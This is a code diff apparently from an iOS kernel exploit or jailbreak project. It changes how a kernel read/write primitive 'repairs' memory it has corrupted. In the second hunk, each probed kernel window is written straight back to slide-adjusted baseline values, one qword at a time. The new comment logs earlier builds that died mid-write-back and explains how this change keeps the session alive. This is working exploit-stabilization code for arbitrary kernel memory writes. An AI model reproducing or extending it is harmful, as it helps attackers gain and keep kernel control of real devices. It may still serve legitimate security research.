@@ -622,11 +622,21 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // did not rewrite during it). If the bomb's fuel is the window's
     // repinned state, the repair kills it; S2B's diff proves the engine
     // races (or does not) the write-back.
-    // beta53: probe-set snapshots instead of full-window reads (see the
-    // kSmearProbeWindows comment -- the fuse, not the data, is the budget).
+    // beta56 -- interleaved probe+repair. The ladder of deaths: beta54
+    // (probe -> 42-write REPAIR storm) and beta55 (same, suppressUnloads
+    // already YES from the top of begin, per-write lines) BOTH died at
+    // S2-start +31.5 s -- ~7 writes into the write-back, no crash report,
+    // no panic: a write-path/admission cliff in the 42-write storm, not an
+    // unload teardown (beta55 had zero tickets and still died). So there is
+    // no storm: each probe window is read, diffed, and written back
+    // immediately (12 x ~3.15 s ~ 38 s), the standalone REPAIR phase and
+    // S2B go away, and the NEXT run's S2 is the verification (its diff
+    // against the embedded baseline shows whether the prior write-back
+    // held). suppressUnloads stays YES from the top of begin (the
+    // teardown-driven bomb stays dead); the session then runs the normal
+    // flow -- keepalive, dumps, rehint, watchdog, socket setup, inspect --
+    // and the question is whether it simply survives.
     [self smearProbeAgainstBaselineWithTag:@"S2"];
-    [self smearRepairBaselineWithTag:@"REPAIR"];
-    [self smearProbeAgainstBaselineWithTag:@"S2B"];
 
     // Keep-alive queue created + pre-warmed HERE, before carrier prep and
     // the first ANE load: panic #16 showed the keep-alive source (armed in
@@ -1243,6 +1253,34 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                     @"%016llx)", qwordOffset,
                     (unsigned long long)expected, (unsigned long long)value,
                     (unsigned long long)base]];
+            }
+        }
+        // beta56: write this window's two qwords straight back to the
+        // baseline -- one write per probe, never a storm. A write that
+        // fails is logged and does not stop the loop.
+        for (size_t half = 0; half < 2; ++half) {
+            const uint64_t qwordOffset = offset + half * sizeof(uint64_t);
+            uint64_t expected = 0;
+            for (size_t entry = 0;
+                 entry < sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
+                 ++entry) {
+                const KRWSmearBaselineEntry *baseline =
+                    &kSmearBaseline[entry];
+                if (baseline->offset != qwordOffset) continue;
+                expected = baseline->slideRelative
+                    ? (uint64_t)(base + baseline->value)
+                    : (uint64_t)baseline->value;
+                break;
+            }
+            NSError *writeError = nil;
+            if ([self write64ExactAtAddress:address + half * sizeof(uint64_t)
+                                     value:expected error:&writeError]) {
+                [self emit:[NSString stringWithFormat:@"KRW SMEAR REPAIR "
+                                  @"+0x%03zx ok", qwordOffset]];
+            } else {
+                [self emit:[NSString stringWithFormat:@"KRW SMEAR REPAIR "
+                                  @"+0x%03zx failed %@", qwordOffset,
+                                  writeError.localizedDescription ?: @"unknown"]];
             }
         }
     }
